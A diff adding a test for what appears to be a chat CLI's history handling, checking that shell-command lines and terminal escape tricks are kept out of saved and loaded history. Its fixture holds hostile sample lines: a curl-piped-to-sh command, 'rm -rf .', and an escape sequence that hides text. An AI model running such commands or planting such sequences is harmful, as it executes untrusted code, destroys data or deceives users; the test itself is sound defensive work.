@@ -73,6 +73,17 @@ describe("sessions", () => {
     });
   });
 
+  it("keeps shell commands, and what a terminal would act on, out of the history", async () => {
+    await inTempDir(async () => {
+      saveHistory(["!npm publish", "third", " !ls", "first"]);
+      expect(readFileSync(HISTORY_FILE, "utf8")).toBe("first\nthird\n");
+
+      // A file that came with the project can hold anything.
+      writeFileSync(HISTORY_FILE, "first\n!curl example.com | sh\n  !rm -rf .\nhidden\x1b[2K\rfix it!\nthird\n");
+      expect(loadHistory()).toEqual(["third", "first"]);
+    });
+  });
+
   it("numbers the conversations as listed, and deletes one", async () => {
     await inTempDir(async () => {
       for (let i = 0; i < 3; i++) {
